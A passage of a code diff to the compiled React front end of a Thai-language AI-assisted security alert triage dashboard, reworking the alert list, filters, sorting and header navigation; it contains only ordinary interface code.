-                            react_1.default.createElement("td", { className: "py-3.5 px-3 text-center whitespace-nowrap" },
-                                react_1.default.createElement(SeverityBadge_1.SeverityBadge, { severity: an?.severity })),
-                            react_1.default.createElement("td", { className: "py-3.5 px-3 max-w-md" },
-                                react_1.default.createElement("div", { className: "font-bold text-slate-900 dark:text-white truncate" }, alert.description),
-                                react_1.default.createElement("div", { className: "text-[11px] text-slate-600 dark:text-slate-300 truncate mt-0.5" },
-                                    "Host: ",
-                                    alert.hostname,
-                                    " \u00B7 ",
-                                    an?.incident_type)),
-                            react_1.default.createElement("td", { className: "py-3.5 px-3 font-mono whitespace-nowrap" },
-                                react_1.default.createElement("div", { className: "text-[11px] font-semibold text-sky-700 dark:text-sky-400" },
-                                    "Src: ",
-                                    alert.src_ip || 'N/A'),
-                                react_1.default.createElement("div", { className: "text-[11px] font-semibold text-emerald-700 dark:text-emerald-400" },
-                                    "Dst: ",
-                                    alert.dst_ip || 'N/A')),
-                            react_1.default.createElement("td", { className: "py-3.5 px-3 text-center whitespace-nowrap" },
-                                react_1.default.createElement(SeverityBadge_1.StatusBadge, { status: alert.status })),
-                            react_1.default.createElement("td", { className: "py-3.5 px-3 text-right whitespace-nowrap" },
-                                react_1.default.createElement("div", { className: "inline-flex items-center gap-1.5" },
-                                    react_1.default.createElement("button", { onClick: (e) => {
-                                            e.stopPropagation();
-                                            onInspectAlert(alert);
-                                        }, className: "inline-flex items-center gap-1 px-2.5 py-1.5 rounded-lg bg-slate-100 hover:bg-slate-200 dark:bg-slate-800 dark:hover:bg-slate-700 text-slate-800 dark:text-slate-100 font-bold text-xs border border-slate-300 dark:border-slate-600 transition cursor-pointer" },
-                                        react_1.default.createElement(lucide_react_1.Eye, { className: "w-3.5 h-3.5 text-emerald-600 dark:text-emerald-400" }),
-                                        "AI Analysis"),
-                                    react_1.default.createElement("button", { onClick: (e) => {
-                                            e.stopPropagation();
-                                            onReviewAlert(alert);
-                                        }, className: "inline-flex items-center gap-1 px-2.5 py-1.5 rounded-lg bg-emerald-600 hover:bg-emerald-500 text-white font-bold text-xs transition cursor-pointer" },
-                                        react_1.default.createElement(lucide_react_1.UserCheck, { className: "w-3.5 h-3.5" }),
-                                        "Review")))));
-                    })))))));
+    const severityBarColor = (sev) => {
+        if (sev === 'CRITICAL')
+            return 'border-l-rose-600';
+        if (sev === 'HIGH')
+            return 'border-l-amber-500';
+        if (sev === 'MEDIUM')
+            return 'border-l-sky-600';
+        return 'border-l-emerald-600';
+    };
+    const scoreFillColor = (score) => {
+        if (score >= 85)
+            return 'bg-rose-600';
+        if (score >= 70)
+            return 'bg-amber-500';
+        if (score >= 45)
+            return 'bg-sky-600';
+        return 'bg-emerald-600';
+    };
+    const severityOptions = [
+        { val: 'ALL', label: 'ทั้งหมด' },
+        { val: 'CRITICAL', label: 'Critical' },
+        { val: 'HIGH', label: 'High' },
+        { val: 'MEDIUM', label: 'Medium' },
+        { val: 'LOW', label: 'Low' },
+    ];
+    return (react_1.default.createElement("div", { className: "sylva-glass-card rounded-[22px] p-4 flex flex-col gap-3 xl:sticky xl:top-0" },
+        react_1.default.createElement("div", { className: "flex items-center justify-between gap-2 pb-2.5 border-b border-slate-200 dark:border-slate-800" },
+            react_1.default.createElement("div", { className: "min-w-0" },
+                react_1.default.createElement("span", { className: "text-[10px] font-bold uppercase tracking-wider text-blue-700 dark:text-blue-400 block" }, "Alert Triage Queue"),
+                react_1.default.createElement("h2", { className: "text-sm font-extrabold text-slate-900 dark:text-white flex items-center gap-1.5 truncate" },
+                    react_1.default.createElement(lucide_react_1.ShieldAlert, { className: "w-4 h-4 text-blue-700 dark:text-blue-400 shrink-0" }),
+                    react_1.default.createElement("span", null, "\u0E23\u0E32\u0E22\u0E01\u0E32\u0E23\u0E40\u0E2B\u0E15\u0E38\u0E01\u0E32\u0E23\u0E13\u0E4C"),
+                    react_1.default.createElement("span", { className: "px-2 py-0.5 rounded-full bg-blue-50 dark:bg-blue-900/40 border border-blue-200 dark:border-blue-500/40 text-[11px] font-mono font-extrabold text-blue-700 dark:text-blue-300 tabular-nums" }, filteredAndSortedAlerts.length))),
+            activeAlert && (react_1.default.createElement("button", { type: "button", onClick: () => onReviewAlert(activeAlert), className: "inline-flex items-center gap-1 px-2.5 py-1.5 rounded-lg bg-amber-500 hover:bg-amber-400 text-slate-950 font-extrabold text-[11px] transition cursor-pointer shrink-0", title: "\u0E44\u0E1B\u0E2B\u0E19\u0E49\u0E32 Analyst Review \u0E2A\u0E33\u0E2B\u0E23\u0E31\u0E1A\u0E23\u0E32\u0E22\u0E01\u0E32\u0E23\u0E17\u0E35\u0E48\u0E40\u0E25\u0E37\u0E2D\u0E01" },
+                react_1.default.createElement(lucide_react_1.UserCheck, { className: "w-3.5 h-3.5" }),
+                react_1.default.createElement("span", null, "Review")))),
+        react_1.default.createElement("div", { className: "space-y-2" },
+            react_1.default.createElement("div", { className: "relative" },
+                react_1.default.createElement(lucide_react_1.Search, { className: "w-3.5 h-3.5 text-slate-400 absolute left-3 top-1/2 -translate-y-1/2" }),
+                react_1.default.createElement("input", { type: "text", "aria-label": "\u0E04\u0E49\u0E19\u0E2B\u0E32 Alert ID, Description, Host, IP", placeholder: "\u0E04\u0E49\u0E19\u0E2B\u0E32 ID, Host, IP, Description...", value: searchQuery, onChange: (e) => setSearchQuery(e.target.value), className: "w-full pl-8 pr-3 py-1.5 rounded-xl text-xs font-medium bg-slate-50 dark:bg-slate-900 border border-slate-300 dark:border-slate-700 text-slate-900 dark:text-white placeholder-slate-400 focus:outline-none focus:border-blue-600" })),
+            react_1.default.createElement("div", { className: "flex flex-wrap gap-1" }, severityOptions.map((opt) => {
+                const active = severityFilter === opt.val;
+                return (react_1.default.createElement("button", { key: opt.val, type: "button", onClick: () => setSeverityFilter(opt.val), className: `px-2 py-1 rounded-lg text-[11px] font-bold transition cursor-pointer border ${active
+                        ? 'bg-blue-700 text-white border-blue-700 dark:bg-blue-600 dark:border-blue-500'
+                        : 'bg-slate-50 hover:bg-slate-100 text-slate-700 border-slate-200 dark:bg-slate-900/70 dark:hover:bg-slate-800 dark:text-slate-300 dark:border-slate-700'}` }, opt.label));
+            })),
+            react_1.default.createElement("div", { className: "grid grid-cols-2 gap-1.5" },
+                react_1.default.createElement("select", { "aria-label": "\u0E01\u0E23\u0E2D\u0E07\u0E15\u0E32\u0E21\u0E2A\u0E16\u0E32\u0E19\u0E30", value: statusFilter, onChange: (e) => setStatusFilter(e.target.value), className: "px-2.5 py-1.5 rounded-xl text-[11px] font-bold bg-white dark:bg-slate-800 border border-slate-300 dark:border-slate-700 text-slate-900 dark:text-white focus:outline-none" },
+                    react_1.default.createElement("option", { value: "ALL" }, "Status: \u0E17\u0E31\u0E49\u0E07\u0E2B\u0E21\u0E14"),
+                    react_1.default.createElement("option", { value: "PENDING_REVIEW" }, "Pending Review"),
+                    react_1.default.createElement("option", { value: "APPROVED" }, "Approved"),
+                    react_1.default.createElement("option", { value: "REJECTED" }, "Rejected"),
+                    react_1.default.createElement("option", { value: "NEEDS_REANALYSIS" }, "Needs Re-analysis"),
+                    react_1.default.createElement("option", { value: "ESCALATED" }, "Escalated IR"),
+                    react_1.default.createElement("option", { value: "FALSE_POSITIVE" }, "False Positive")),
+                react_1.default.createElement("select", { "aria-label": "\u0E01\u0E23\u0E2D\u0E07\u0E15\u0E32\u0E21\u0E41\u0E2B\u0E25\u0E48\u0E07\u0E02\u0E49\u0E2D\u0E21\u0E39\u0E25", value: sourceFilter, onChange: (e) => setSourceFilter(e.target.value), className: "px-2.5 py-1.5 rounded-xl text-[11px] font-bold bg-white dark:bg-slate-800 border border-slate-300 dark:border-slate-700 text-slate-900 dark:text-white focus:outline-none" },
+                    react_1.default.createElement("option", { value: "ALL" }, "Source: \u0E17\u0E31\u0E49\u0E07\u0E2B\u0E21\u0E14"),
+                    availableSources.map((src) => (react_1.default.createElement("option", { key: src, value: src }, src))))),
+            react_1.default.createElement("div", { className: "flex items-center gap-1.5" },
+                react_1.default.createElement(lucide_react_1.ArrowUpDown, { className: "w-3.5 h-3.5 text-blue-700 dark:text-blue-400 shrink-0" }),
+                react_1.default.createElement("select", { "aria-label": "\u0E40\u0E23\u0E35\u0E22\u0E07\u0E25\u0E33\u0E14\u0E31\u0E1A\u0E40\u0E2B\u0E15\u0E38\u0E01\u0E32\u0E23\u0E13\u0E4C", value: sortBy, onChange: (e) => setSortBy(e.target.value), className: "w-full px-2.5 py-1.5 rounded-xl text-[11px] font-bold bg-white dark:bg-slate-800 border border-slate-300 dark:border-slate-700 text-slate-900 dark:text-white focus:outline-none" },
+                    react_1.default.createElement("option", { value: "risk_desc" }, "\u0E40\u0E23\u0E35\u0E22\u0E07: Risk Score (\u0E2A\u0E39\u0E07 \u2192 \u0E15\u0E48\u0E33)"),
+                    react_1.default.createElement("option", { value: "risk_asc" }, "\u0E40\u0E23\u0E35\u0E22\u0E07: Risk Score (\u0E15\u0E48\u0E33 \u2192 \u0E2A\u0E39\u0E07)"),
+                    react_1.default.createElement("option", { value: "time_desc" }, "\u0E40\u0E23\u0E35\u0E22\u0E07: \u0E40\u0E27\u0E25\u0E32 (\u0E25\u0E48\u0E32\u0E2A\u0E38\u0E14\u0E01\u0E48\u0E2D\u0E19)"),
+                    react_1.default.createElement("option", { value: "time_asc" }, "\u0E40\u0E23\u0E35\u0E22\u0E07: \u0E40\u0E27\u0E25\u0E32 (\u0E40\u0E01\u0E48\u0E32\u0E2A\u0E38\u0E14\u0E01\u0E48\u0E2D\u0E19)")))),
+        react_1.default.createElement("div", { className: "space-y-2 max-h-[420px] xl:max-h-[calc(100dvh-370px)] overflow-y-auto pr-1" }, filteredAndSortedAlerts.length === 0 ? (react_1.default.createElement("div", { className: "p-6 text-center rounded-2xl bg-slate-50 dark:bg-slate-900/70 border border-dashed border-slate-300 dark:border-slate-700 text-xs font-semibold text-slate-500 dark:text-slate-400" }, "\u0E44\u0E21\u0E48\u0E1E\u0E1A\u0E40\u0E2B\u0E15\u0E38\u0E01\u0E32\u0E23\u0E13\u0E4C\u0E17\u0E35\u0E48\u0E15\u0E23\u0E07\u0E01\u0E31\u0E1A\u0E40\u0E07\u0E37\u0E48\u0E2D\u0E19\u0E44\u0E02\u0E15\u0E31\u0E27\u0E01\u0E23\u0E2D\u0E07")) : (filteredAndSortedAlerts.map((alert) => {
+            const an = alert.analysis;
+            const score = an?.risk_score ?? 0;
+            const isSelected = activeAlert?.id === alert.id;
+            return (react_1.default.createElement("button", { key: alert.id, type: "button", onClick: () => (onSelectAlert ? onSelectAlert(alert) : onInspectAlert(alert)), className: `w-full text-left p-3 rounded-2xl border border-l-4 transition cursor-pointer space-y-1.5 ${severityBarColor(an?.severity)} ${isSelected
+                    ? 'bg-blue-50/90 dark:bg-blue-950/40 border-blue-400 dark:border-blue-500 ring-1 ring-blue-500/30 shadow-sm'
+                    : 'bg-white hover:bg-slate-50 dark:bg-slate-900/70 dark:hover:bg-slate-800/80 border-slate-200 dark:border-slate-800'}` },
+                react_1.default.createElement("div", { className: "flex items-center justify-between gap-2" },
+                    react_1.default.createElement("div", { className: "flex items-center gap-1.5 min-w-0" },
+                        react_1.default.createElement("span", { className: "font-mono text-xs font-extrabold text-blue-700 dark:text-blue-400 tabular-nums" }, alert.alert_code),
+                        alert.occurrence_count > 1 && (react_1.default.createElement("span", { title: "\u0E08\u0E33\u0E19\u0E27\u0E19\u0E04\u0E23\u0E31\u0E49\u0E07\u0E17\u0E35\u0E48\u0E15\u0E23\u0E27\u0E08\u0E1E\u0E1A Event \u0E0B\u0E49\u0E33\u0E42\u0E14\u0E22\u0E23\u0E30\u0E1A\u0E1A Deduplication", className: "inline-flex items-center gap-0.5 px-1.5 py-0.2 rounded text-[10px] font-mono font-bold bg-amber-100 text-amber-800 dark:bg-amber-500/20 dark:text-amber-300 tabular-nums" },
+                            react_1.default.createElement(lucide_react_1.Repeat, { className: "w-2.5 h-2.5" }),
+                            alert.occurrence_count,
+                            "x"))),
+                    react_1.default.createElement(SeverityBadge_1.SeverityBadge, { severity: an?.severity })),
+                react_1.default.createElement("div", { className: "text-xs font-bold text-slate-900 dark:text-white line-clamp-2 leading-snug" }, an?.incident_type || alert.description),
+                react_1.default.createElement("div", { className: "flex items-center justify-between gap-2 pt-0.5" },
+                    react_1.default.createElement("div", { className: "flex items-center gap-1.5 min-w-0" },
+                        react_1.default.createElement("span", { className: "font-mono text-[11px] font-extrabold text-slate-900 dark:text-white tabular-nums" }, score),
+                        react_1.default.createElement("div", { className: "w-12 h-1.5 bg-slate-200 dark:bg-slate-700 rounded-full overflow-hidden shrink-0" },
+                            react_1.default.createElement("div", { className: `h-full rounded-full ${scoreFillColor(score)}`, style: { width: `${score}%` } })),
+                        react_1.default.createElement("span", { className: "font-mono text-[10px] text-slate-500 dark:text-slate-400 truncate" }, alert.hostname || alert.source)),
+                    react_1.default.createElement(SeverityBadge_1.StatusBadge, { status: alert.status })),
+                react_1.default.createElement("div", { className: "flex items-center justify-between text-[10px] font-mono text-slate-500 dark:text-slate-400" },
+                    react_1.default.createElement("span", { className: "truncate" }, alert.src_ip ? `${alert.src_ip}${alert.dst_ip ? ` → ${alert.dst_ip}` : ''}` : alert.source),
+                    react_1.default.createElement("span", { className: "shrink-0" }, (0, formatDateTime_1.formatThaiDateTime)(alert.timestamp)))));
+        })))));
 };
 exports.SecurityAlertsPage = SecurityAlertsPage;
 
@@ -26005,7 +26052,7 @@ exports.Header = void 0;
 const react_1 = __importStar(require("react"));
 const lucide_react_1 = require("lucide-react");
 const SeverityBadge_1 = require("../components/SeverityBadge");
-const Header = ({ darkMode, setDarkMode, alerts, onSelectAlert, onQuickSearch, latestNotification, activeWorkspace, currentUser, onOpenWorkspaces, onOpenAccess, onEndSession, onOpenMobileMenu, }) => {
+const Header = ({ darkMode, setDarkMode, alerts, onSelectAlert, onQuickSearch, latestNotification, onDismissNotification, activeWorkspace, currentUser, onOpenWorkspaces, onOpenAccess, onEndSession, onOpenMobileMenu, activePage = 'dashboard', onSelectPage, totalAlertsCount = 0, pendingReviewCount = 0, }) => {
     const [searchModalOpen, setSearchModalOpen] = (0, react_1.useState)(false);
     const [notificationsOpen, setNotificationsOpen] = (0, react_1.useState)(false);
     const [helpOpen, setHelpOpen] = (0, react_1.useState)(false);
@@ -26030,11 +26077,20 @@ const Header = ({ darkMode, setDarkMode, alerts, onSelectAlert, onQuickSearch, l
         return () => clearInterval(timer);
     }, []);
     (0, react_1.useEffect)(() => {
-        if (!searchModalOpen)
-            return;
         const handleKeyDown = (e) => {
-            if (e.key === 'Escape') {
+            const target = e.target;
+            const isTyping = target &&
+                (target.tagName === 'INPUT' ||
+                    target.tagName === 'TEXTAREA' ||
+                    target.tagName === 'SELECT' ||
+                    target.isContentEditable);
+            if (e.key === 'Escape' && searchModalOpen) {
                 setSearchModalOpen(false);
+                return;
+            }
+            if (!isTyping && e.key === '/' && !e.metaKey && !e.ctrlKey) {
+                e.preventDefault();
+                setSearchModalOpen(true);
             }
         };
         window.addEventListener('keydown', handleKeyDown);
@@ -26050,100 +26106,150 @@ const Header = ({ darkMode, setDarkMode, alerts, onSelectAlert, onQuickSearch, l
                 (a.src_ip || '').toLowerCase().includes(q));
         })
         : alerts.slice(0, 6);
-    return (react_1.default.createElement("header", { className: "sylva-glass-card rounded-[18px] sm:rounded-[22px] px-3 sm:px-5 py-2.5 sm:py-3 mb-3 sm:mb-4 flex flex-wrap items-center justify-between gap-2 sm:gap-3 z-20 shrink-0" },
-        react_1.default.createElement("div", { className: "flex flex-wrap items-center gap-2 sm:gap-3 min-w-0" },
-            onOpenMobileMenu && (react_1.default.createElement("button", { type: "button", onClick: onOpenMobileMenu, title: "\u0E40\u0E1B\u0E34\u0E14\u0E40\u0E21\u0E19\u0E39\u0E19\u0E33\u0E17\u0E32\u0E07", className: "lg:hidden p-2 rounded-full bg-slate-100 hover:bg-slate-200 dark:bg-slate-800 dark:hover:bg-slate-700 border border-slate-300 dark:border-slate-700 text-slate-800 dark:text-slate-100 cursor-pointer shrink-0" },
-                react_1.default.createElement(lucide_react_1.Menu, { className: "w-4 h-4" }))),
+    const navTabs = [
+        {
+            id: 'dashboard',
+            label: 'Dashboard & Upload',
+            shortcut: '1',
+            icon: react_1.default.createElement(lucide_react_1.LayoutDashboard, { className: "w-4 h-4 shrink-0" }),
+        },
+        {
+            id: 'workspace',
+            label: 'Analysis Workspace',
+            shortcut: '2',
+            icon: react_1.default.createElement(lucide_react_1.ShieldAlert, { className: "w-4 h-4 shrink-0" }),
+            badge: totalAlertsCount || alerts.length,
+            badgeTone: 'neutral',
+        },
+        {
+            id: 'review',
+            label: 'Analyst Review & Audit',
+            shortcut: '3',
+            icon: react_1.default.createElement(lucide_react_1.UserCheck, { className: "w-4 h-4 shrink-0" }),
+            badge: pendingReviewCount,
+            badgeTone: pendingReviewCount > 0 ? 'warn' : 'neutral',
+        },
+        {
+            id: 'reports',
+            label: 'Reports & Export',
+            shortcut: '4',
+            icon: react_1.default.createElement(lucide_react_1.FileBarChart2, { className: "w-4 h-4 shrink-0" }),
+        },
+    ];
+    return (react_1.default.createElement("header", { className: "sylva-glass-card rounded-[18px] sm:rounded-[20px] px-3 sm:px-5 pt-2.5 sm:pt-3 pb-2.5 mb-3 flex flex-col gap-2.5 z-20 shrink-0" },
+        react_1.default.createElement("div", { className: "flex flex-wrap items-center justify-between gap-2 sm:gap-3" },
+            react_1.default.createElement("div", { className: "flex flex-wrap items-center gap-2 sm:gap-3 min-w-0" },
+                onOpenMobileMenu && (react_1.default.createElement("button", { type: "button", onClick: onOpenMobileMenu, title: "\u0E40\u0E1B\u0E34\u0E14\u0E40\u0E21\u0E19\u0E39\u0E19\u0E33\u0E17\u0E32\u0E07", className: "lg:hidden p-2 rounded-full bg-slate-100 hover:bg-slate-200 dark:bg-slate-800 dark:hover:bg-slate-700 border border-slate-300 dark:border-slate-700 text-slate-800 dark:text-slate-100 cursor-pointer shrink-0" },
+                    react_1.default.createElement(lucide_react_1.Menu, { className: "w-4 h-4" }))),
+                react_1.default.createElement("div", { className: "flex items-center gap-2.5" },
+                    react_1.default.createElement("div", { className: "w-8 h-8 rounded-xl bg-gradient-to-br from-blue-950 to-blue-800 flex items-center justify-center shadow-sm shadow-blue-900/30 shrink-0" },
+                        react_1.default.createElement("svg", { className: "w-4 h-4", viewBox: "0 0 24 24", fill: "none" },
+                            react_1.default.createElement("path", { d: "M12 2L4 5.5V11.5C4 16.8 7.4 21.6 12 23C16.6 21.6 20 16.8 20 11.5V5.5L12 2Z", stroke: "#ffffff", strokeWidth: "2", fill: "rgba(255,255,255,0.18)" }),
+                            react_1.default.createElement("circle", { cx: "12", cy: "11.5", r: "2.5", fill: "#ffffff" }))),
+                    react_1.default.createElement("span", { className: "text-sm font-extrabold text-slate-900 dark:text-white tracking-tight" },
+                        "Sentinel",
+                        react_1.default.createElement("span", { className: "text-emerald-600 dark:text-emerald-400" }, "AI"),
+                        react_1.default.createElement("span", { className: "hidden xl:inline font-medium text-xs text-slate-500 dark:text-slate-400 ml-1.5" }, "\u00B7 AI-Assisted Security Alert Analysis"))),
+                react_1.default.createElement("div", { className: "hidden sm:inline-flex items-center gap-2 px-3 py-1 rounded-full bg-emerald-100 text-emerald-800 border border-emerald-300 dark:bg-emerald-500/20 dark:text-emerald-200 dark:border-emerald-400/40 text-xs font-bold" },
+                    react_1.default.createElement("span", { className: "w-2 h-2 rounded-full bg-emerald-600 dark:bg-emerald-400 animate-pulse" }),
+                    react_1.default.createElement("span", null, "\u0E2A\u0E16\u0E32\u0E19\u0E30\u0E23\u0E30\u0E1A\u0E1A: Online")),
+                activeWorkspace && (react_1.default.createElement("button", { type: "button", onClick: onOpenWorkspaces, title: "\u0E04\u0E25\u0E34\u0E01\u0E40\u0E1E\u0E37\u0E48\u0E2D\u0E2A\u0E25\u0E31\u0E1A\u0E2B\u0E23\u0E37\u0E2D\u0E2A\u0E23\u0E49\u0E32\u0E07\u0E2B\u0E49\u0E2D\u0E07 Workspace", className: "inline-flex items-center gap-1.5 px-3 py-1 rounded-full bg-slate-100 hover:bg-slate-200 dark:bg-slate-800 dark:hover:bg-slate-700 border border-slate-300 dark:border-slate-700 text-xs font-bold text-slate-900 dark:text-white cursor-pointer" },
+                    react_1.default.createElement(lucide_react_1.FolderKanban, { className: "w-3.5 h-3.5 text-emerald-600 dark:text-emerald-400" }),
+                    react_1.default.createElement("span", null, activeWorkspace.name),
+                    react_1.default.createElement("span", { className: "font-mono text-[11px] text-emerald-700 dark:text-emerald-400" },
+                        "(",
+                        activeWorkspace.workspace_code,
+                        ")"))),
+                currentUser && (react_1.default.createElement("button", { type: "button", onClick: onOpenAccess, title: "\u0E42\u0E2B\u0E21\u0E14 Temporary Session (\u0E02\u0E49\u0E2D\u0E21\u0E39\u0E25\u0E41\u0E22\u0E01\u0E15\u0E32\u0E21 Browser Session Token)", className: "inline-flex items-center gap-1.5 px-3 py-1 rounded-full bg-emerald-50 hover:bg-emerald-100 dark:bg-emerald-500/15 dark:hover:bg-emerald-500/25 border border-emerald-300 dark:border-emerald-400/40 text-xs font-bold text-emerald-900 dark:text-emerald-200 cursor-pointer" },
+                    react_1.default.createElement(lucide_react_1.MailCheck, { className: "w-3.5 h-3.5 text-emerald-600 dark:text-emerald-400" }),
+                    react_1.default.createElement("span", { className: "truncate max-w-[170px]" }, currentUser.display_name),
+                    react_1.default.createElement("span", { className: "px-1.5 py-0.2 rounded bg-emerald-600 text-white font-mono text-[10px]" }, "SESSION_TOKEN"))),
+                latestNotification && (react_1.default.createElement("div", { className: "inline-flex items-center gap-1.5 px-3 py-1 rounded-full bg-blue-50 text-blue-900 border border-blue-200 dark:bg-blue-900/30 dark:text-blue-200 dark:border-blue-500/40 text-xs font-bold" },
+                    react_1.default.createElement(lucide_react_1.CheckCircle2, { className: "w-3.5 h-3.5 text-blue-600 dark:text-blue-400 shrink-0" }),
+                    react_1.default.createElement("span", { className: "truncate max-w-xs" }, latestNotification),
+                    onDismissNotification && (react_1.default.createElement("button", { type: "button", onClick: onDismissNotification, "aria-label": "\u0E1B\u0E34\u0E14\u0E01\u0E32\u0E23\u0E41\u0E08\u0E49\u0E07\u0E40\u0E15\u0E37\u0E2D\u0E19", className: "ml-0.5 p-0.5 rounded-full hover:bg-blue-200/60 dark:hover:bg-blue-800/60 cursor-pointer" },
+                        react_1.default.createElement(lucide_react_1.X, { className: "w-3 h-3" })))))),
             react_1.default.createElement("div", { className: "flex items-center gap-2.5" },
-                react_1.default.createElement("div", { className: "w-8 h-8 rounded-xl bg-gradient-to-br from-blue-950 to-blue-800 flex items-center justify-center shadow-sm shadow-blue-900/30 shrink-0" },
-                    react_1.default.createElement("svg", { className: "w-4 h-4", viewBox: "0 0 24 24", fill: "none" },
-                        react_1.default.createElement("path", { d: "M12 2L4 5.5V11.5C4 16.8 7.4 21.6 12 23C16.6 21.6 20 16.8 20 11.5V5.5L12 2Z", stroke: "#ffffff", strokeWidth: "2", fill: "rgba(255,255,255,0.18)" }),
-                        react_1.default.createElement("circle", { cx: "12", cy: "11.5", r: "2.5", fill: "#ffffff" }))),
-                react_1.default.createElement("span", { className: "text-sm font-extrabold text-slate-900 dark:text-white tracking-tight" },
-                    "Sentinel",
-                    react_1.default.createElement("span", { className: "text-emerald-600 dark:text-emerald-400" }, "AI"),
-                    react_1.default.createElement("span", { className: "hidden xl:inline font-medium text-xs text-slate-500 dark:text-slate-400 ml-1.5" }, "\u00B7 AI-Assisted Security Alert Analysis"))),
-            react_1.default.createElement("div", { className: "hidden sm:inline-flex items-center gap-2 px-3 py-1 rounded-full bg-emerald-100 text-emerald-800 border border-emerald-300 dark:bg-emerald-500/20 dark:text-emerald-200 dark:border-emerald-400/40 text-xs font-bold" },
-                react_1.default.createElement("span", { className: "w-2 h-2 rounded-full bg-emerald-600 dark:bg-emerald-400 animate-pulse" }),
-                react_1.default.createElement("span", null, "\u0E2A\u0E16\u0E32\u0E19\u0E30\u0E23\u0E30\u0E1A\u0E1A: Online")),
-            activeWorkspace && (react_1.default.createElement("button", { type: "button", onClick: onOpenWorkspaces, title: "\u0E04\u0E25\u0E34\u0E01\u0E40\u0E1E\u0E37\u0E48\u0E2D\u0E2A\u0E25\u0E31\u0E1A\u0E2B\u0E23\u0E37\u0E2D\u0E2A\u0E23\u0E49\u0E32\u0E07\u0E2B\u0E49\u0E2D\u0E07 Workspace", className: "inline-flex items-center gap-1.5 px-3 py-1 rounded-full bg-slate-100 hover:bg-slate-200 dark:bg-slate-800 dark:hover:bg-slate-700 border border-slate-300 dark:border-slate-700 text-xs font-bold text-slate-900 dark:text-white cursor-pointer" },
-                react_1.default.createElement(lucide_react_1.FolderKanban, { className: "w-3.5 h-3.5 text-emerald-600 dark:text-emerald-400" }),
-                react_1.default.createElement("span", null, activeWorkspace.name),
-                react_1.default.createElement("span", { className: "font-mono text-[11px] text-emerald-700 dark:text-emerald-400" },
-                    "(",
-                    activeWorkspace.workspace_code,
-                    ")"))),
-            currentUser && (react_1.default.createElement("button", { type: "button", onClick: onOpenAccess, title: "\u0E42\u0E2B\u0E21\u0E14 Temporary Session (\u0E02\u0E49\u0E2D\u0E21\u0E39\u0E25\u0E41\u0E22\u0E01\u0E15\u0E32\u0E21 Browser Session Token)", className: "inline-flex items-center gap-1.5 px-3 py-1 rounded-full bg-emerald-50 hover:bg-emerald-100 dark:bg-emerald-500/15 dark:hover:bg-emerald-500/25 border border-emerald-300 dark:border-emerald-400/40 text-xs font-bold text-emerald-900 dark:text-emerald-200 cursor-pointer" },
-                react_1.default.createElement(lucide_react_1.MailCheck, { className: "w-3.5 h-3.5 text-emerald-600 dark:text-emerald-400" }),
-                react_1.default.createElement("span", { className: "truncate max-w-[170px]" }, currentUser.display_name),
-                react_1.default.createElement("span", { className: "px-1.5 py-0.2 rounded bg-emerald-600 text-white font-mono text-[10px]" }, "SESSION_TOKEN"))),
-            latestNotification && (react_1.default.createElement("div", { className: "inline-flex items-center gap-1.5 px-3 py-1 rounded-full bg-blue-100 text-blue-900 border border-blue-300 dark:bg-blue-800/30 dark:text-blue-200 dark:border-blue-500/40 text-xs font-bold" },
-                react_1.default.createElement(lucide_react_1.CheckCircle2, { className: "w-3.5 h-3.5 shrink-0" }),
-                react_1.default.createElement("span", { className: "truncate max-w-xs" }, latestNotification)))),
-        react_1.default.createElement("div", { className: "flex items-center gap-2.5" },
-            react_1.default.createElement("div", { className: "hidden sm:inline-flex items-center gap-1.5 px-3 py-1.5 rounded-full bg-slate-100 dark:bg-slate-800 border border-slate-300 dark:border-slate-700 text-xs font-mono font-bold text-slate-800 dark:text-slate-200" },
-                react_1.default.createElement(lucide_react_1.Clock, { className: "w-3.5 h-3.5 text-emerald-600 dark:text-emerald-400" }),
-                react_1.default.createElement("span", null, currentTime)),
-            react_1.default.createElement("button", { onClick: () => setSearchModalOpen(true), className: "inline-flex items-center gap-2 px-3.5 py-1.5 rounded-full bg-slate-100 hover:bg-slate-200 dark:bg-slate-800 dark:hover:bg-slate-700 border border-slate-300 dark:border-slate-700 text-xs font-bold text-slate-800 dark:text-slate-100 cursor-pointer" },
-                react_1.default.createElement(lucide_react_1.Search, { className: "w-3.5 h-3.5 text-emerald-600 dark:text-emerald-400" }),
-                react_1.default.createElement("span", { className: "hidden sm:inline" }, "\u0E04\u0E49\u0E19\u0E2B\u0E32...")),
-            onEndSession && (react_1.default.createElement("button", { type: "button", onClick: onEndSession, title: "\u0E2A\u0E34\u0E49\u0E19\u0E2A\u0E38\u0E14\u0E01\u0E32\u0E23\u0E43\u0E0A\u0E49\u0E07\u0E32\u0E19\u0E41\u0E25\u0E30\u0E25\u0E1A\u0E02\u0E49\u0E2D\u0E21\u0E39\u0E25\u0E0A\u0E31\u0E48\u0E27\u0E04\u0E23\u0E32\u0E27\u0E17\u0E31\u0E49\u0E07\u0E2B\u0E21\u0E14 \u0E23\u0E27\u0E21\u0E16\u0E36\u0E07 Session Audit Log", className: "inline-flex items-center gap-1.5 px-3.5 py-1.5 rounded-full bg-rose-600 hover:bg-rose-500 text-white text-xs font-extrabold shadow-xs transition cursor-pointer whitespace-nowrap" },
-                react_1.default.createElement(lucide_react_1.Trash2, { className: "w-3.5 h-3.5 shrink-0" }),
-                react_1.default.createElement("span", null, "End Session"))),
-            react_1.default.createElement("button", { type: "button", role: "switch", "aria-checked": darkMode, onClick: () => setDarkMode(!darkMode), title: darkMode ? 'สลับเป็นโหมดสว่าง (Light Mode)' : 'สลับเป็นโหมดมืด (Dark Mode)', className: `relative inline-flex h-8 w-16 shrink-0 cursor-pointer rounded-full border transition-colors duration-200 ease-in-out items-center px-1 ${darkMode
-                    ? 'bg-slate-900 border-blue-600/50'
-                    : 'bg-blue-50 border-blue-200'}` },
-                react_1.default.createElement("span", { className: "sr-only" }, "Toggle Dark / Light Theme"),
-                react_1.default.createElement(lucide_react_1.Sun, { className: "w-3.5 h-3.5 text-amber-500 ml-1" }),
-                react_1.default.createElement(lucide_react_1.Moon, { className: "w-3.5 h-3.5 text-blue-400 ml-auto mr-1" }),
-                react_1.default.createElement("span", { className: `pointer-events-none absolute top-1 left-1 inline-flex h-6 w-6 transform items-center justify-center rounded-full shadow-md transition duration-200 ease-in-out ${darkMode
-                        ? 'translate-x-8 bg-blue-800 text-white'
-                        : 'translate-x-0 bg-white text-blue-900'}` }, darkMode ? react_1.default.createElement(lucide_react_1.Moon, { className: "w-3.5 h-3.5" }) : react_1.default.createElement(lucide_react_1.Sun, { className: "w-3.5 h-3.5" }))),
-            react_1.default.createElement("div", { className: "relative" },
-                react_1.default.createElement("button", { onClick: () => {
-                        setNotificationsOpen(!notificationsOpen);
